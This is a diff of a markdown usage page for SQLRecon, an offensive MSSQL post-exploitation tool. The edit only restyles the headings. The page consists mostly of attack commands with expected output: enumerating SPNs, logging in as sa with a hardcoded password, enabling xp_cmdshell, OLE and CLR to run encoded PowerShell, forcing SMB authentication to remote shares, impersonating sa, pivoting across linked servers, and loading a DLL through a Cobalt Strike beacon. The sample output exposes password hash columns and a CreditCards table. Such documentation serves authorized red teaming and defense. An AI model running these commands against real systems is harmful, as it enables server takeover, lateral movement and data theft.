@@ -1,4 +1,4 @@
-# Examples
+# Enumeration
 
 ## Enumerating Active Directory for MSSQL SPNs 
 `SQLRecon.exe -e domain`
@@ -34,7 +34,7 @@ SPN:           MSSQLSvc/sql-1.testlab.local:1433
 LastLogon:     12/01/0423 14:20:24
 ```
 
-## Authenticating using Windows credentials
+# Authenticating using Windows credentials
 `SQLRecon.exe -a Windows -s SQL01 -d master -m whoami`
 
 Expected output:
@@ -50,7 +50,7 @@ User is a member of public role
 User is NOT a member of sysadmin role
 ```
 
-## Authenticating using Local credentials
+# Authenticating using Local credentials
 `SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m whoami`
 
 Expected output:
@@ -60,7 +60,7 @@ Expected output:
 sa
 ```
 
-## Authenticating using Azure AD credentials
+# Authenticating using Azure AD credentials
 `SQLRecon.exe -a azure -s azure.domain.com -d master -r domain.com -u skawa -p Password123 -m whoami`
 
 Expected output:
@@ -70,8 +70,8 @@ Expected output:
 skawa@domain.com
 ```
 
-## Using Standard Modules
-**info**
+# Using Standard Modules
+## info
 
 `SQLRecon.exe -a Windows -s SQL01 -d master -m info`
 
@@ -98,7 +98,7 @@ IsSysAdmin:             Yes
 ActiveSessions:         1
 ```
 
-**query**
+## query
 
 `SQLRecon.exe -a Windows -s SQL01 -d master -m query -o "select @@version;"`
 
@@ -115,7 +115,7 @@ Microsoft SQL Server 2019 (RTM) - 15.0.2000.5 (X64)
  |
 ```
 
-**whoami**
+## whoami
 
 `SQLRecon.exe -a Windows -s SQL01 -d master -m whoami`
 
@@ -132,7 +132,7 @@ User is a member of public role
 User is NOT a member of sysadmin role
 ```
 
-**databases**
+## databases
 
 `SQLRecon.exe -a Windows -s SQL01 -d master -m databases`
 
@@ -149,7 +149,7 @@ dbid | name | crdate | filename |
 5 | AdventureWorksLT2019 | 3/17/2022 1:45:04 PM | C:\Program Files\Microsoft SQL Server\MSSQL15.SQLEXPRESS\MSSQL\DATA\AdventureWorksLT2012.mdf |
 ```
 
-**tables**
+## tables
 
 Ensure that you set the `-o` parameter to the database you want retrieve tables from.
 
@@ -170,7 +170,7 @@ AdventureWorksLT2019 | SalesLT | Product | BASE TABLE |
 <snipped>
 ```
 
-**search**
+## search
 
 Ensure that you set the database parameter (-d) to the database you want to search.
 
@@ -186,7 +186,7 @@ Customer | PasswordHash |
 Customer | PasswordSalt |
 ```
 
-**smb**
+## smb
 
 `SQLRecon.exe -a Windows -s SQL01 -d master -m smb -o \\192.168.40.12\tmp`
 
@@ -195,7 +195,7 @@ Expected output:
 [+] Sending SMB Request to: \\192.168.40.12\tmp
 ```
 
-**enablexp**
+## enablexp
 
 `SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m enablexp`
 
@@ -206,7 +206,7 @@ Expected output:
 SUCCESS: Enabled xp_cmdshell
 ```
 
-**disablexp**
+## disablexp
 
 `SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m disablexp`
 
@@ -217,7 +217,7 @@ Expected output:
 SUCCESS: Disabled xp_cmdshell
 ```
 
-**xpcmd**
+## xpcmd
 
 `SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m xpcmd -o tasklist`
 
@@ -242,7 +242,7 @@ wininit.exe                    508 Services                   0      7,056 K |
 ```
 
 
-**enableole**
+## enableole
 
 `SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m enableole`
 
@@ -253,7 +253,7 @@ Expected output:
 SUCCESS: Enabled Ole Automation Procedures
 ```
 
-**disableole**
+## disableole
 
 `SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m disableole`
 
@@ -264,7 +264,7 @@ Expected output:
 SUCCESS: Disabled Ole Automation Procedures
 ```
 
-**olecmd**
+## olecmd
 
 `SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m olecmd -o "powershell -exec bypass -nop -E SQBFAF..."`
 
@@ -279,7 +279,7 @@ Expected output:
 [+] Successfully executed command. Destroyed sp_oamethod.
 ```
 
-**enableclr**
+## enableclr
 
 `SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m enableclr`
 
@@ -290,7 +290,7 @@ Expected output:
 SUCCESS: Enabled CLR
 ```
 
-**disableclr**
+## disableclr
 
 `SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m disableclr`
 
@@ -301,7 +301,7 @@ Expected output:
 SUCCESS: Disabled CLR
 ```
 
-**clr**
+## clr
 
 Please note that the DLL has to reside on the compromised host. For example, if you are using a C2 framework like Cobalt Strike, you will need to:
 - Upload hollow.dll to the system you have a beacon on
@@ -329,7 +329,7 @@ Expected output:
 [+] Cleaning up. Deleting DLL, stored procedure and hash from sp_add_trusted_assembly.
 ```
 
-**agentstatus**
+## agentstatus
 
 `SQLRecon.exe -a Local -s SQL03 -u sa -p Password123 -d master -m agentstatus`
 
@@ -344,7 +344,7 @@ job_id | name | enabled | date_created | date_modified |
 0b2cc596-983a-44a4-85fd-722256c10242 | syspolicy_purge_history | 1 | 3/29/2022 2:24:59 PM | 3/29/2022 2:25:00 PM |
 ```
 
-**agentcmd**
+## agentcmd
 
 `SQLRecon.exe -a Local -u sa -p Password123 -s SQL03 -d master -m agentcmd -o "powershell -exec bypass -nop -E SQBFAF..."`
 
@@ -361,7 +361,7 @@ Expected output:
 SUCCESS: Deleting job
 ```
 
-**impersonate**
+## impersonate
 
 `SQLRecon.exe -a Windows -s SQL02 -d master -m impersonate`
 
@@ -375,7 +375,7 @@ name |
 sa |
 ```
 
-**links**
+## links
 
 `SQLRecon.exe -a Windows -s SQL02 -d master -m links`
 
@@ -390,7 +390,7 @@ SQL02 | SQLNCLI | SQL02 |
 
 ## Using Impersonation Modules
 
-**iwhoami**
+## iwhoami
 
 `SQLRecon.exe -a Windows -s SQL02 -d master -m iwhoami -i sa`
 
@@ -407,7 +407,7 @@ User is a member of public role
 User is a member of sysadmin role
 ```
 
-**iquery**
+## iquery
 
 `SQLRecon.exe -a Windows -s SQL02 -d master -m iquery -i sa -o "select system_user;"`
 
@@ -420,7 +420,7 @@ column0 |
 sa |
 ```
 
-**ienablexp**
+## ienablexp
 
 `SQLRecon.exe -a Windows -s SQL02 -d master -m ienablexp -i sa`
 
@@ -431,7 +431,7 @@ Expected output:
 SUCCESS: Enabled xp_cmdshell
 ```
 
-**idisablexp**
+## idisablexp
 
 `SQLRecon.exe -a Windows -s SQL02 -d master -m idisablexp -i sa`
 
@@ -442,7 +442,7 @@ Expected output:
 SUCCESS: Disabled xp_cmdshell
 ```
 
-**ixpcmd**
+## ixpcmd
 
 `SQLRecon.exe -a Windows -s SQL02 -d master -m ixpcmd -i sa -o "powershell -nop -noexit ps"`
 
@@ -462,7 +462,7 @@ Handles  NPM(K)    PM(K)      WS(K)     CPU(s)     Id  SI ProcessName
     324      14     2820      11012       1.91   2356   2 csrss      
 ```
 
-**ienableole**
+## ienableole
 
 `SQLRecon.exe -a Windows -s SQL02 -d master -m ienableole -i sa`
 
@@ -473,7 +473,7 @@ Expected output:
 SUCCESS: Enabled Ole Automation Procedures
 ```
 
-**idisableole**
+## idisableole
 
 `SQLRecon.exe -a Windows -s SQL02 -d master -m idisableole -i sa`
 
@@ -484,7 +484,7 @@ Expected output:
 SUCCESS: Disabled Ole Automation Procedures
 ```
 
-**iolecmd**
+## iolecmd
 
 `SQLRecon.exe -a Windows -s SQL02 -d master -m iolecmd -i sa -o "powershell -exec bypass -nop -E SQBFAF..."`
 
@@ -499,7 +499,7 @@ Expected output:
 [+] Successfully executed command. Destroyed sp_oamethod.
 ```
 
-**ienableclr**
+## ienableclr
 
 `SQLRecon.exe -a Windows -s SQL02 -d master -m ienableclr -i sa`
 
@@ -510,7 +510,7 @@ Expected output:
 SUCCESS: Enabled CLR
 ```
 
-**idisableclr**
+## idisableclr
 
 `SQLRecon.exe -a Windows -s SQL02 -d master -m idisableclr -i sa`
 
@@ -521,7 +521,7 @@ Expected output:
 SUCCESS: Disabled CLR
 ```
 
-**iclr**
+## iclr
 
 Please note that the DLL has to reside on the compromised host. For example, if you are using a C2 framework like Cobalt Strike, you will need to:
 - Upload hollow.dll to the system you have a beacon on
@@ -551,7 +551,7 @@ Expected output:
 [+] Cleaning up. Deleting DLL, stored procedure and hash from sp_add_trusted_assembly.
 ```
 
-**iagentstatus**
+## iagentstatus
 
 `SQLRecon.exe -a Windows -s SQL03 -d master -m iagentstatus -i sa`
 
@@ -566,7 +566,7 @@ job_id | name | enabled | date_created | date_modified |
 0b2cc596-983a-44a4-85fd-722256c10242 | syspolicy_purge_history | 1 | 3/29/2022 2:24:59 PM | 3/29/2022 2:25:00 PM |
 ```
 
-**iagentcmd**
+## iagentcmd
 
 `SQLRecon.exe -a Windows -s SQL03 -d master -m iagentcmd -o "powershell -exec bypass -nop -E SQBFAF..."`
 
@@ -585,7 +585,7 @@ SUCCESS: Deleting job
 
 ## Using Linked SQL Server Modules
 
-**lquery**
+## lquery
 
 `SQLRecon.exe -a Windows -s SQL01 -d master -m lquery -l SQL02 -o "SELECT @@SERVERNAME;"`
 
@@ -598,7 +598,7 @@ column0 |
 SQL02\SQLEXPRESS |
 ```
 
-**lwhoami**
+## lwhoami
 
 `SQLRecon.exe -a Windows -s SQL01 -d master -m lwhoami -l SQL02`
 
@@ -617,7 +617,7 @@ User is a member of public role
 User is a member of sysadmin role
 ```
 
-**ldatabases**
+## ldatabases
 
 `SQLRecon.exe -a Windows -s SQL01 -d master -m ldatabases -l SQL02`
 
@@ -634,7 +634,7 @@ dbid | name | crdate | filename |
 5 | SuperSecretDB | 3/17/2022 4:17:27 PM | C:\Program Files\Microsoft SQL Server\MSSQL15.SQLEXPRESS\MSSQL\DATA\SuperSecretDB.mdf |
 ```
 
-**ltables**
+## ltables
 
 `SQLRecon.exe -a Windows -s SQL01 -d master -m ltables -l SQL02 -o SuperSecretDB`
 
@@ -647,7 +647,7 @@ TABLE_CATALOG | TABLE_SCHEMA | TABLE_NAME | TABLE_TYPE |
 SuperSecretDB | dbo | CreditCards | BASE TABLE |
 ```
 
-**lsmb**
+## lsmb
 
 `SQLRecon.exe -a Windows -s SQL01 -d master -m lsmb -o \\192.168.0.48\test -l SQL02`
 
@@ -656,7 +656,7 @@ Expected output:
 [+] Sending SMB Request from SQL02 to \\192.168.0.48\test via sql01
 ```
 
-**lenablerpc**
+## lenablerpc
 
 `SQLRecon.exe -a Local -u sa -p Password123 -s SQL01 -d master -m lenablerpc -l SQL02`
 
@@ -667,7 +667,7 @@ Expected output:
 SUCCESS: Enabled RPC
 ```
 
-**ldisablerpc**
+## ldisablerpc
 
 `SQLRecon.exe -a Local -u sa -p Password123 -s SQL01 -d master -m ldisablerpc -l SQL02`
 
@@ -678,7 +678,7 @@ Expected output:
 SUCCESS: Disabled RPC
 ```
 
-**lenablexp**
+## lenablexp
 
 `SQLRecon.exe -a Windows -s SQL01 -d master -m lenablexp -l SQL02`
 
@@ -689,7 +689,7 @@ Expected output:
 SUCCESS: Enabled xp_cmdshell
 ```
 
-**ldisablexp**
+## ldisablexp
 
 `SQLRecon.exe -a Windows -s SQL01 -d master -m ldisablexp -l SQL02`
 
@@ -700,7 +700,7 @@ Expected output:
 SUCCESS: Disabled xp_cmdshell
 ```
 
-**lxpcmd**
+## lxpcmd
 
 `SQLRecon.exe -a Windows -s SQL01 -d master -m lxpcmd -l SQL02 -o "powershell -exec bypass -nop -E SQBFAF..."`
 
@@ -711,7 +711,7 @@ Expected output:
 SUCCESS: Command Executed
 ```
 
-**lenableole**
+## lenableole
 
 `SQLRecon.exe -a Windows -s SQL01 -d master -m lenableole -l SQL02`
 
@@ -722,7 +722,7 @@ Expected output:
 SUCCESS: Enabled OLE Automation Procedures
 ```
 
-**ldisableole**
+## ldisableole
 
 `SQLRecon.exe -a Windows -s SQL01 -d master -m ldisableole -l SQL02`
 
@@ -733,7 +733,7 @@ Expected output:
 SUCCESS: Disabled OLE Automation Procedures
 ```
 
-**lolecmd**
+## lolecmd
 
 `SQLRecon.exe -a Windows -s SQL01 -d master -m lolecmd -l SQL02 -o "powershell -exec bypass -nop -E SQBFAF..."`
 
@@ -748,7 +748,7 @@ Expected output:
 [+] Successfully executed command. Destroyed sp_oamethod.
 ```
 
-**lenableclr**
+## lenableclr
 
 `SQLRecon.exe -a Windows -s SQL01 -d master -m lenableclr -l SQL02`
 
@@ -759,7 +759,7 @@ Expected output:
 SUCCESS: Enabled CLR
 ```
 
-**ldisableclr**
+## ldisableclr
 
 `SQLRecon.exe -a Windows -s SQL01 -d master -m ldisableclr -l SQL02`
 
@@ -770,7 +770,7 @@ Expected output:
 SUCCESS: Disabled CLR
 ```
 
-**lagentstatus**
+## lagentstatus
 
 `SQLRecon.exe -a Windows -s SQL02 -d master -m lagentstatus -l SQL03`
 
